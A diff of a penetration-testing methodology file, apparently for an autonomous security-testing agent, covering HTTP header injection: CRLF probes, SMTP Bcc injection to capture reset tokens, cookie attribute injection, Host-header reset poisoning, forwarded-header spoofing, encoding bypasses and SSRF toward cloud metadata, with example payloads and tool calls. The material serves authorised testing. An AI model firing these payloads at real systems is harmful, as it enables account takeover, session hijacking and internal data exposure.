@@ -1,6 +1,6 @@
 ---
 name: header-injection
-description: HTTP header injection testing covering CRLF / response splitting, cache poisoning, Host-header confusion, cookie fixation, and proxy / forwarding header smuggling
+description: Header injection into responses, cookies, mail and caches; browsers block splitting, so target non-browser consumers and downstream parsers.
 class: header_injection
 tier: conditional
 display_name: HTTP Header Injection (CRLF, Response Splitting, Forwarded-Header Abuse)
@@ -31,236 +31,125 @@ aliases:
 ---
 # HTTP Header Injection
 
-Header injection turns user input into protocol-level control: response splitting, cache poisoning, session fixation, authentication bypass, and downstream parser confusion can trace back to a server-controlled header value that was not normalized. The bug usually lives in middle layers — frameworks that copy a request value into a response header, proxies that trust forwarded headers, caches keyed on something the attacker influences. Impact depends on which downstream component consumes the injected field and how.
+## When this applies
 
-## Attack Surface
+- A parameter, path segment, or cookie value appears in a response header: `Location`, `Set-Cookie`, `Content-Disposition`, `Content-Type`, `Link`, `Refresh`, `ETag`, or a custom `X-*`.
+- A request header is echoed back: `Referer` on an error page, `User-Agent` in a correlation ID, `X-Forwarded-*` in a debug or health endpoint, `Origin` in CORS.
+- Mail flows where a display name, subject, reply-to, or return-path comes from user input.
+- Download endpoints that build a filename from user input.
+- A cache or CDN sits in front and `Vary`/`Age`/`X-Cache` are present.
+- An h2 edge talks to an h1 origin, or an internal proxy re-emits headers — the translator is where CRLF can reappear.
 
-**Input shapes that reach headers**
-- Query/body/path values echoed into `Set-Cookie`, `Location`, `Content-Type`, `Content-Disposition`, `Link`, custom `X-*`
-- Request headers re-emitted into responses (Referer, User-Agent, X-Forwarded-*, custom correlation IDs)
-- Webhook / callback flows where the server constructs outbound requests using user-supplied URLs (Host, Referer)
-- Outbound email headers (To/From/Subject) populated from user input
+## Mature-program reality
 
-**Code patterns that enable injection**
-- Direct concatenation of user input into header values without CR/LF stripping
-- Frameworks that accept header values as strings and serialize verbatim (no normalization)
-- Proxy chains trusting `X-Forwarded-*` / `Forwarded` / `X-Real-IP` set by an upstream that anyone can spoof
-- `X-HTTP-Method-Override` and similar method-shaping headers respected past auth layers
+Browser-level response splitting is dead. Chrome and Firefox reject CR/LF in header values; Node, Go, nginx and Werkzeug reject or strip them; Cloudflare normalises. A `%0d%0a` in `Location` that yields a second HTTP response is not a 2026 finding, and a report built on it will be closed.
 
-**Transports and parser layers**
-- HTTP/1.0, HTTP/1.1, HTTP/2, HTTP/3 each parse framing differently
-- CDN / reverse proxy → application server (where each side may disagree on framing)
-- Chunked transfer encoding boundaries and multipart/form-data delimiters
+What is still live, and where the class actually breaks:
 
-## High-Value Targets
+1. **SMTP header injection.** Display name, subject, reply-to and return-path are commonly concatenated into `From:`, `Subject:`, `Reply-To:` without CRLF stripping. Inject `\r\nBcc: attacker@evil` to receive the reset token sent to your victim test account; inject `\r\nContent-Type: text/html` to turn a plain notification into HTML; inject a second `From:` to spoof the sender. Many frameworks sanitise the body and forget the headers. This is the highest-yield branch on modern targets.
+2. **`Set-Cookie` attribute injection.** Custom session code that does `Set-Cookie: session=<value>` lets a value containing `; Domain=.target.com; Path=/` widen scope to every subdomain, `; SameSite=None; Secure` permit cross-site inclusion, or `; Max-Age=0` destroy the session. A same-name cookie with a broader `Domain` shadows the real one (cookie tossing) even when the value itself is opaque.
+3. **`Content-Disposition` filename injection.** Modern browsers strip CRLF, but `filename*=UTF-8''...` (RFC 5987) parser differentials, unquoted semicolons, and quoted-string escapes still produce wrong filenames or content-type confusion in download managers, Electron shells and legacy clients.
+4. **`Location` consumed by a machine, not a browser.** Link previewers, webhook validators, PDF renderers, "import from URL", and SSRF-protected fetchers follow `Location`. Injecting an internal host or `file://`/`gopher://` (where the client supports it) turns header control into SSRF. The browser refusing to navigate is irrelevant.
+5. **`X-Accel-Redirect` (nginx) and `X-Sendfile` (Apache).** These are server directives, not client responses. If user input reaches them, internal-only files become readable; combine with path traversal in the value.
+6. **`Refresh: 0; url=...`.** Legacy clients, Electron, mobile webviews and some crawlers honour it where `Location` filters do not. `javascript:` is blocked by modern browsers; an off-domain `https://` target is not.
+7. **Cache header injection.** `Cache-Control: public, max-age=31536000` on a per-user response, or `Vary` manipulation, changes who can receive the response. `Age` is set by the cache — spoofing it is pointless.
+8. **Log injection.** CRLF in a value written to an access log forges lines, hides requests from SIEM rules, and can inject into downstream log processors. Low severity alone; useful to suppress detection during a chain.
+9. **Outbound request header injection.** A server that builds a webhook or internal API call from user input can be made to emit `\r\n` inside an outbound header, splitting the outbound request and smuggling to an internal service. This is the header-injection-to-desync bridge.
 
-- Password-reset and account-recovery flows (Host header determines the link sent to the user)
-- OAuth / SSO redirect endpoints (`Location`, `redirect_uri` echoes)
-- Auth gateways that trust `X-Forwarded-For` / `X-Real-IP` for IP allowlists or rate limits
-- CDN / WAF caches (poisoning a public cache with a per-user response)
-- Multi-tenant routing keyed on Host or `X-Tenant-Id`
-- File-download endpoints (`Content-Disposition` filename derived from user input)
-- Outbound notification / email systems where user input lands in the message header
+Header *name* injection and obs-fold are mostly dead at the edge but still parsed by some IIS and custom parsers. Over h2, CRLF in a value is a protocol error at a compliant edge; the h2→h1 translator is the place to retest.
 
-## Reconnaissance
+## Fingerprint first
 
-### Header Inventory
+Send `x7canary` in every candidate input and diff **all** response headers, not the body. `list_requests` and `view_request` give the raw exchange; `verify_boolean_differential` normalises timestamps and nonces so a real header appears.
 
-- Enumerate every response header that varies with input — flip query / body / cookie values and diff `Set-Cookie`, `Location`, `Content-Type`, `Content-Disposition`, `ETag`, `Vary`, custom `X-*`
-- For each varying header, identify the source field (user-controlled vs. server-derived)
-- Look for request headers reflected into responses (Referer in error pages, User-Agent in correlation IDs, X-Forwarded-Host echoed back)
+Then send `%0d%0aX-Canary: 1` and classify the outcome:
 
-### CR/LF and Whitespace Variants
+| Result | Meaning | Next |
+|---|---|---|
+| `X-Canary: 1` is a real response header | injection at this layer | rung 3/6/7 |
+| canary appears only in the body | reflection, not injection | look for another sink |
+| `400`/`500` with no canary | strict parser at this hop | try raw bytes, then other inputs |
+| connection closed | parser aborted | this hop is hardened |
 
-- Bare LF (`%0a`), bare CR (`%0d`), CRLF (`%0d%0a`)
-- Double encoding (`%250d%250a`) for WAFs that decode once
-- Overlong UTF-8 of CR/LF (`%c0%8d`, `%c0%8a`) — invalid per spec but accepted by some parsers
-- Unicode line/paragraph separators (`%e2%80%a8` U+2028, `%e2%80%a9` U+2029) — sometimes folded to LF by intermediaries
-- Tab (`%09`) — RFC 7230 allows tabs in field values, useful for sneaking past simple `\s+` filters
-- Null byte (`%00`) — can truncate the header value in some parsers
+Repeat with a raw `\r\n` (not percent-encoded) via `repeat_request`. If raw works but encoded does not, a decode layer exists before the sink; if encoded works but raw does not, the client library is sanitising and you need a raw socket. Read `Server`, `X-Powered-By`, `Via`, `CF-Ray` and the error page style: Java/Tomcat usually strips, Node's `setHeader` throws, PHP's `header()` warns, Go's `net/http` rejects, Python/Werkzeug rejects.
 
-### Parser and Server Fingerprinting
+## Test ladder
 
-- `Server`, `Via`, `X-Powered-By`, `X-AspNet-Version`, `X-Served-By`, `CF-Ray`, `X-Amzn-RequestId` reveal the stack
-- `Vary`, `Age`, `X-Cache`, `CF-Cache-Status` reveal caching layer and key composition
-- Same payload over HTTP/1.1 vs HTTP/2 vs chunked — diff status, headers, body length to map parsing differences
-- Compare `Host` and `X-Forwarded-Host` precedence: send both with different values and observe which wins in redirects, links, log entries
+### Rung 1 — Reflection map
 
-## Key Vulnerabilities
+Flip each query/body/cookie value to a unique canary and record every header whose value changes. Include `Referer`, `User-Agent`, `X-Forwarded-For`, `Origin`, and any custom correlation header. The map is the attack surface; do this before any payload.
 
-### CRLF Response Splitting
+### Rung 2 — Header oracle
 
-Inject `\r\n\r\n` to terminate the current response and prepend a second attacker-controlled response. Cache or downstream proxy may key on the first response and serve the second to other users.
+Probe `%0d%0aX-Canary: 1` in each mapped input. Oracle: a new header line, not a body string. This is the cheapest true/false in the class.
 
-```
-GET /redirect?to=foo%0d%0aSet-Cookie:%20admin=1%0d%0a%0d%0a<html>poisoned</html> HTTP/1.1
-```
+### Rung 3 — Body split
 
-Request smuggling is a separate request-boundary vulnerability involving disagreement between two HTTP parsers, not simply response header injection at the request layer. Load `http_request_smuggling` when conflicting lengths, transfer coding, HTTP/2 downgrades, or connection desynchronization are in scope.
+Probe `%0d%0a%0d%0aHTTP/1.1 200 OK%0d%0aContent-Type: text/html%0d%0a%0d%0a<p>x7canary</p>`. Oracle: a downstream cache or proxy serves the second response to another request. Without that consumer, a split in your own socket is not impact.
 
-### Cache Poisoning
+### Rung 4 — Encoding ladder
 
-- **Unkeyed input → keyed response**: input that influences the response body but not the cache key (an `X-Forwarded-Host` echoed in a link, an unkeyed query parameter reflected in HTML)
-- **`Vary` manipulation**: inject a `Vary` header to over-fragment the cache (DoS-flavored) or under-fragment it (cross-user serving)
-- **`X-Forwarded-Proto` / `X-Forwarded-Host` poisoning**: backend uses these to build canonical URLs in the response; CDN caches the response with attacker-controlled links
-- **`Cache-Control` injection**: flip `private` to `public` (or vice versa) to change cache eligibility; inject `max-age=999999` for persistent poisoning, or `max-age=0` / `no-cache` to flush — `Age` is generated by the cache itself and isn't a freshness control, don't bother with it
-- **Web cache deception**: trick the cache into storing an authenticated response at a public-looking URL (`/account/profile.css`) by appending a cacheable extension
+Try, in order: `%0a`, `%0d`, `%0d%0a`, `%250d%250a`, `%c0%8d%c0%8a` (overlong UTF-8), `%e2%80%a8`/`%e2%80%a9` (U+2028/2029), `%00`, `%09`. Mixing `%0d%0A` and `%0D%0a` defeats naive case-sensitive filters. `%00` truncates in some C parsers; a tab is legal inside a field value and slips `\s+` filters.
 
-### Host Header Confusion
+### Rung 5 — Obs-fold and header-name games
 
-Backends often trust `Host` (or `X-Forwarded-Host`) when constructing absolute URLs — password reset emails, OAuth `redirect_uri`, canonical link tags. Sending a forged Host produces a reset link pointing at attacker-controlled infrastructure that still carries the victim's reset token.
+Probe `X-Foo: a\r\n b` (continuation line), `X-Foo\r\n : b` (space before colon), `X-Foo\x00: b`, and duplicate `X-Foo` with different casing. Oracle: the folded or malformed name is unfolded into a single value by one parser and treated as a new header by another. Mostly useful against legacy origins and custom proxies, not Cloudflare.
 
-```
-POST /password-reset HTTP/1.1
-Host: attacker.tld
-```
+### Rung 6 — Cookie attribute injection
 
-Also test: precedence between `Host` and `X-Forwarded-Host`, IPv6 bracketing (`Host: [::1]:80`), trailing dot (`Host: example.com.`), and port confusion (`Host: example.com:@attacker.tld`).
+If a cookie value is concatenated, inject `; Domain=.target.com`, `; Path=/`, `; SameSite=None; Secure`, `; Max-Age=31536000`, and a second cookie with the same name. Oracle: the browser's cookie jar shows the widened scope or the shadowing cookie (`view_request` on the next request). Proves session fixation or scope escalation, not just reflection.
 
-### Cookie / Set-Cookie Manipulation
+### Rung 7 — Email header injection
 
-- Inject `Domain=.example.com` or `Path=/` to widen scope of an attacker-set cookie
-- Inject `SameSite=None; Secure` to allow cross-site inclusion
-- Inject `Max-Age=999999999` for persistence, or `Max-Age=-1` to nuke the victim's session
-- Inject a cookie with the same name as a real session cookie — precedence rules let a same-domain attacker shadow it (cookie tossing)
-- Reflected cookie XSS: if a cookie value is later rendered unescaped in HTML, the injection point is the header but the sink is the page
+On invite, reset, contact, share, and receipt flows, inject `%0d%0aBcc: <your mailbox>` and `%0d%0aContent-Type: text/html` into the display name and subject. Oracle: `check_mailbox` shows the injected recipient received the message, or the message arrives as HTML. Use `configure_callback_endpoint` for the address and `check_callback_hits` if the mail contains a link. This is the branch most likely to pay on a mature target.
 
-### Proxy and Forwarding Header Spoofing
+### Rung 8 — Downstream consumer
 
-The `X-Forwarded-*` family is informational — there is no protocol guarantee about who set them. Any application that trusts them past the boundary it controls is exploitable.
+- `Location` → does a server-side fetcher follow it? Point at `http://169.254.169.254/latest/meta-data/` and at an internal hostname; check for internal content or a callback from the server's IP.
+- `X-Accel-Redirect: /internal/...` → request an internal path and compare to a direct 404.
+- `Content-Disposition` → does a browser or download client execute the filename? Test `filename="x.html"` and `filename*=UTF-8''x%0d%0a...`.
 
-- `X-Forwarded-For: 127.0.0.1` to bypass IP allowlists or rate limits keyed on client IP
-- `X-Forwarded-Proto: https` to satisfy "HTTPS-only" checks while still using HTTP
-- `X-Forwarded-Host: attacker.tld` for the Host-confusion variants above
-- `X-Real-IP`, `Client-IP`, `True-Client-IP`, `CF-Connecting-IP`, `Forwarded` (RFC 7239) — same trust class under different conventions; select evidence-supported variants for the observed proxy/CDN stack
-- `X-Original-URL` / `X-Rewrite-URL` (IIS, ASP.NET) — server-side URL rewriting after auth check, classic admin-panel auth bypass
+### Rung 9 — Cache header injection
 
-### Content-Type / Encoding Confusion
+If you can inject `Cache-Control` or `Vary` into a response, check whether a per-user response becomes `public` and whether a second principal receives it. `Cache-Control: public, max-age=31536000` plus a cacheable path is a cross-user leak; `Vary: X-Random` per request is a fragmentation DoS.
 
-- Inject `Content-Type: text/html` into an endpoint that returned JSON; browsers may sniff and render → XSS
-- Inject `Content-Disposition: inline` to switch a download into in-page rendering
-- *Absence* of `X-Content-Type-Options: nosniff` is what enables the sniffing attacks above; the header is a hardening control, not an attack surface — but if a server sets it inconsistently across endpoints, target the ones that don't
-- Compare MIME validators with browser parsing of duplicate or comma-joined `Content-Type` values. Record first/last valid member behavior and invalid-parameter recovery for each consumer.
+### Rung 10 — h2 downgrade
 
-### Internal Redirect and Handler Confusion
+Send the CRLF payload as an h2 header value; a compliant edge rejects it. If the edge is an h2→h1 translator, retest at the h1 origin or through a path that bypasses the h2 validator. Oracle: the origin's response contains the injected header while the edge's own response does not.
 
-- Determine whether CGI/FastCGI/WSGI-style response headers can trigger an internal redirect instead of an external response.
-- Trace which request fields survive the redirect: content type, handler, method, authorization result, path, and environment.
-- Test whether response metadata is reused as an internal handler, proxy target, template type, or interpreter selection.
-- Compare direct access controls with the internally dispatched resource. A protected URL may be unreachable directly while the same handler is invokable through a clean internal redirect.
-- Treat CRLF injection and response-controlling SSRF as possible inputs to this chain, then validate handler selection before using a privileged handler.
+## Verification discipline
 
-### XSS via Response Headers
+- **Baseline:** the same request with a benign value. **Control:** the same payload in a parameter that is not reflected. The probe must differ from both.
+- The injected value must be **parsed by the consumer you claim**. A header in the response is not impact; a cookie in the jar, a `Bcc` delivery, a cache `HIT` for a second principal, or an internal file body is.
+- For splitting, prove a downstream cache/proxy served the second response to a request you did not send. Otherwise downgrade to "header injection, no demonstrated impact".
+- For cookie injection, show the cookie jar and the next request carrying the injected cookie; a `Set-Cookie` string alone is not fixation.
+- For email, show the raw message headers from `check_mailbox`, including the injected `Bcc`/`Content-Type`, not just "an email arrived".
+- For SSRF via `Location`, show internal content or a callback from the server, not a 302.
+- Use `verify_boolean_differential` for the header diff and `replay_across_principals` for cross-user cache claims.
 
-- `Location: javascript:alert(1)` if redirect target is reflected unescaped (browsers usually block, but some legacy clients and Electron-style hosts don't)
-- `Location: data:text/html,<script>alert(1)</script>` — same caveat
-- `Refresh: 0; url=javascript:alert(1)` — the legacy `Refresh` header is a JavaScript-free meta-refresh equivalent
-- Reflected request header XSS: `Referer` echoed into a custom error page, `User-Agent` echoed into a debug header — combine CRLF injection with a body-injection sink
+## Evidence to file
 
-### Open Redirect via Headers
+- Raw request with the exact encoding (`%0d%0a` vs raw CRLF) and the response headers.
+- Baseline and control exchanges, with IDs.
+- The consumer proof: cookie jar, mailbox headers, cache `HIT` on a second client, internal file body, or callback hit.
+- For splitting: the second response and the request that received it.
+- For email: the full received message with `Bcc`/`Content-Type` lines.
+- For cache: poisoned vs clean fetch, `Age`, `X-Cache`, second IP/session.
+- `record_primitive(kind="header_injection", value=<header>, source_surface=...)`.
 
-- `Location` is the obvious one
-- `Refresh: 0; url=https://attacker.tld` — bypasses some `Location`-only filters
-- `Link: <https://attacker.tld>; rel="canonical"` — usually informational but consumed by SEO tooling and some clients
-- `X-Accel-Redirect: /internal/file` (Nginx) — if user input reaches this, internal-only files become accessible
+## Dead ends
 
-### HTTP/2 Pseudo-Header and Frame Confusion
+- `Location: javascript:` and `Location: data:` — modern browsers refuse to navigate; legacy-only.
+- `%0d%0a` response splitting through Cloudflare, Fastly, CloudFront or a current Node/Go origin — stripped or rejected.
+- CRLF in a URL path on a CDN that normalises before routing — the payload never reaches the sink.
+- Reflected `X-Forwarded-For` that is only logged — no consumer, no impact.
+- `Set-Cookie` injection where the framework serialises attributes safely (Express `res.cookie`, Django `set_cookie`) — you can change the value, not the attributes.
+- Assuming `Refresh` works in Chrome — it does, but `javascript:` does not; only an off-domain `https://` target is useful.
+- Header-name injection on an HTTP/2-only edge — the protocol rejects it before the origin sees it.
 
-- HTTP/2 splits headers into pseudo-headers (`:method`, `:path`, `:authority`, `:scheme`) and regular fields. Servers downgrading to HTTP/1.1 sometimes mishandle pseudo-header values, enabling smuggling across the H2 → H1 boundary.
-- HTTP/2 lowercases header names; an upstream H1 filter that's case-sensitive may miss a lowercase variant that the H2 backend then accepts.
-- HEADERS / CONTINUATION frame splitting: payload spans frames, intermediaries differ on whether they reassemble before applying filters.
+## Chain opportunities
 
-## Bypass Techniques
-
-**Encoding**
-- URL-encode (`%0d%0a`) and double-encode (`%250d%250a`) for WAFs that decode the wrong number of times
-- Mix encodings within one payload: `%0d%0A`, `%0D\n`, alternating case
-- Newline-equivalent Unicode: U+2028 / U+2029 (sometimes folded to LF), overlong UTF-8 of CR/LF
-
-**Header normalization edges**
-- Leading / trailing whitespace and tabs in header names and values
-- Header folding (obs-fold per RFC 7230 — formally obsolete, but some parsers still accept continuation lines starting with whitespace)
-- Duplicate headers — RFC says join with `,`; in practice servers pick first, last, or differ from the proxy in front of them
-
-**Method and method-override**
-- `X-HTTP-Method-Override: PUT` (and `X-Method-Override`, `X-HTTP-Method`) to reach state-changing handlers when the framework consults the override before applying method-based authorization
-- Effective from server-side or non-browser clients (curl, internal tooling, server-to-server proxies); from a browser the header is non-safelisted and triggers a CORS preflight, so it isn't a CSRF primitive on its own
-
-**Header name games**
-- Case mangling for filters that key off exact casing
-- Null byte truncation in header name (`X-Forwarded-For\x00Evil`) on parsers that stop at NUL
-
-## Autonomous Metis Tool Orchestration for Header Injection
-
-Testing header injection and response splitting requires preserving exact raw header bytes without client-side normalization:
-
-### 1. Raw Byte Header Preservation via `preserve_framing`
-When injecting raw CR/LF bytes (`%0d%0a`, `\r\n`) or testing response splitting:
-- Use `repeat_request` with `preserve_framing=True`:
-  ```json
-  repeat_request(
-    request_id=req_id,
-    modifications={
-      "headers": {
-        "X-Forwarded-Host": "attacker.example\r\nSet-Cookie: pwned=1"
-      }
-    },
-    preserve_framing=True
-  )
-  ```
-- `preserve_framing=True` prevents the HTTP client library from sanitizing newlines or re-encoding headers, ensuring the exact payload reaches the target server.
-
-### 2. Differential Verification
-- Confirm header reflection or response divergence using `verify_boolean_differential(baseline_request_id=base_id, true_request_id=true_id, false_request_id=false_id)` (which automatically normalizes volatile timestamps and nonces).
-- Record discovered header injection primitives via `record_primitive(primitive_type="header_injection", value=injected_header_name, source_surface=path, description="Unvalidated input reflected into HTTP response headers")`.
-
-## Testing Methodology
-
-1. **Inventory varying headers** — enumerate every response header whose value moves with input
-2. **Probe CR/LF normalization** — inject `%0d%0a` (and the encoding variants) into each varying header source; observe whether the second line lands as a real header
-3. **Test Host / X-Forwarded-Host** — submit a password-reset or any link-generating flow with attacker-controlled Host; confirm the link in the response or follow-up email
-4. **Probe forwarding headers** — spoof `X-Forwarded-For`, `X-Real-IP`, `True-Client-IP`, `CF-Connecting-IP` against IP-restricted endpoints (admin, rate-limited)
-5. **Test cache key / response content split** — find inputs that change the body but not the cache key; confirm a second request from a different session sees the poisoned response
-6. **Test method override** — `X-HTTP-Method-Override` paired with state-changing endpoints reachable via POST or GET
-7. **Route framing discrepancies** — if evidence indicates request-boundary disagreement, switch to `http_request_smuggling`
-8. **Cross-protocol** — replay payloads over HTTP/1.1 and HTTP/2; diff behavior
-9. **Trace internal reprocessing** — where response headers can cause subrequests/internal redirects, diff retained fields and final handler selection
-
-## Validation
-
-1. Show two distinct users (or sessions) receiving content keyed on attacker-supplied header — proves cache poisoning
-2. Capture a password-reset / OAuth link pointing at attacker-controlled host — proves Host injection
-3. Demonstrate the same endpoint returning different auth decisions with and without a forged forwarding header
-4. For response splitting: show a downstream cache or proxy serving the injected second response to an unrelated request
-5. All findings should produce a durable artifact (cached response, sent email, log entry, session change) — transient anomalies are not validation
-6. For internal redirects, capture both the injected response metadata and the final internally selected route/handler
-
-## False Positives
-
-- Headers that vary by input but are correctly keyed in the cache (intentional personalization, Vary set correctly)
-- `X-Forwarded-*` reflected back but only used for logging — not a security boundary, may not be exploitable
-- Browsers blocking `Location: javascript:` or `Location: data:` — capability exists in the protocol but most modern browsers refuse to navigate
-- CRLF appearing in response headers but stripped by an outer proxy before reaching any client or cache
-
-## Impact
-
-- Cross-user cache poisoning (defacement, XSS, account takeover via cached auth response)
-- Account takeover via Host-confused password-reset / OAuth flows
-- Auth bypass on endpoints trusting forwarding headers
-- Session fixation and cookie tossing leading to account hijack
-- Open redirect for phishing / OAuth `redirect_uri` abuse
-- WAF / detection bypass via header-name and encoding tricks
-
-## Pro Tips
-
-1. The fastest win is usually Host / `X-Forwarded-Host` in a password-reset or OAuth flow — try first, costs one request
-2. For cache poisoning, find the *unkeyed* input first (header that influences body but not cache key); the rest follows
-3. `X-HTTP-Method-Override` is high-yield against backends that route on it before checking method-based auth — most useful from server-side / non-browser callers (it triggers CORS preflight in a browser, so not a CSRF primitive)
-4. If a header test exposes message-boundary disagreement, switch to the dedicated request-smuggling workflow and identify the proxy → backend pair
-5. `X-Original-URL` / `X-Rewrite-URL` against IIS / ASP.NET admin endpoints is still a high-yield bypass
-6. Before claiming a CRLF win, verify the second line landed as a real header in the cache or downstream consumer — many servers strip CRLF silently
-7. Outbound email flows are a separate but related surface — user input flowing into SMTP headers (To, Cc, Subject, Reply-To) is its own injection class with the same root cause
-
-## Summary
-
-Header injection is fundamentally a normalization failure: somewhere on the request → response path, user input reached a header value without CR/LF stripping or proper escaping. The impact tiers up from open redirect to cache poisoning to request smuggling depending on which downstream component trusts the resulting header. Audit every header whose value moves with input, and treat every `X-Forwarded-*` / Host trust as a security boundary that needs explicit justification.
+- `record_primitive(kind="header_injection", ...)` → cache poisoning (inject `Cache-Control`/`Vary` or a `Location` on a cacheable path), account takeover (reset-link `Host`/`Location`), SSRF (`X-Accel-Redirect`, `Location` fetcher), XSS (`Content-Type` sniffing, download filename).
+- Email header injection plus a reset flow is a direct ATO primitive: the token lands in your mailbox.
+- Outbound header injection plus an internal service is a desync primitive; load `http_request_smuggling`.
+- `synthesize_attack_chains` only after a consumer proof; a reflected header alone is a note, not a chain.
